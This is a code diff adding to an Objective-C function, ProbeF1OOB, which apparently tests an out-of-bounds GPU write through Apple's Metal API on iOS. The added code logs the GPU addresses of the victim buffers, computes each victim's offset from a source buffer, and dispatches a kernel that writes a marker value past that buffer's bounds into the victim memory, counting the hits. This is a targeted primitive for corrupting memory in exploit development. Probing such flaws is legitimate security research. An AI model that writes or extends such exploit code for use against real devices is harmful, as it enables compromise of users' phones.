@@ -163,6 +163,10 @@ void ProbeF1OOB(void) {
     for (int i = 0; i < NV; i++) {
         victims[i] = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
         memset(victims[i].contents, 0xEE, 0x4000);
+        if (@available(iOS 16.0, *)) {
+            [[ProbeLog shared] log:@"F1OOB: victim[%d] gpuAddress=0x%llx len=%lu",
+                i, (unsigned long long)victims[i].gpuAddress, (unsigned long)victims[i].length];
+        }
     }
 
     NSString *src =
@@ -205,6 +209,35 @@ void ProbeF1OOB(void) {
         }
         [[ProbeLog shared] log:@"F1OOB: idx=0x%x val=0x%x status=%ld victim_hits=%d",
             idx * 4, val, (long)cb.status, hits];
+    }
+
+    if (@available(iOS 16.0, *)) {
+        for (int i = 0; i < NV; i++) {
+            uint64_t fg = f1.gpuAddress;
+            uint64_t vg = victims[i].gpuAddress;
+            if (vg <= fg) continue;
+            uint64_t delta = vg - fg;
+            if (delta >= 0x100000 || (delta % 4) != 0) continue;
+            uint32_t idx = (uint32_t)(delta / 4);
+            uint32_t val = 0x44550000u | (uint32_t)i;
+            id<MTLCommandBuffer> cb = [q commandBuffer];
+            id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
+            [enc setComputePipelineState:pso];
+            [enc setBuffer:f1 offset:0 atIndex:0];
+            [enc setBytes:&idx length:sizeof(idx) atIndex:1];
+            [enc setBytes:&val length:sizeof(val) atIndex:2];
+            [enc dispatchThreads:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+            [enc endEncoding];
+            [cb commit];
+            [cb waitUntilCompleted];
+            uint32_t *p = (uint32_t *)victims[i].contents;
+            int hits = 0;
+            for (int j = 0; j < 0x4000 / 4; j++) {
+                if (p[j] == val) { hits++; break; }
+            }
+            [[ProbeLog shared] log:@"F1OOB target: victim=%d delta=0x%llx idx=0x%x status=%ld hits=%d",
+                i, (unsigned long long)delta, idx * 4, (long)cb.status, hits];
+        }
     }
 
     CFRelease((CFTypeRef)surf);
